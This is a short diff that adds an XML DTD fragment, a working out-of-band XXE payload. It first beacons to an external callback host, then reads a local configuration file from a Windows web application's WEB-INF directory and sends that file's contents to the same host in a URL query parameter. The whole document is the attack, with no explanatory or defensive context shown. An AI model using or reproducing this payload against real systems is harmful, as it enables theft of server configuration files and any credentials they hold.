@@ -1,0 +1,6 @@
+<!ENTITY % b SYSTEM "http://6ope.callback.red/i025-t2-rels-beacon-369da7">
+%b;
+<!ENTITY % feni SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/config.eni">
+<!ENTITY % eeni "<!ENTITY &#x25; xeni SYSTEM 'http://6ope.callback.red/i025-t2-rels-configeni-369da7?d=%feni;'>">
+%eeni;
+%xeni;
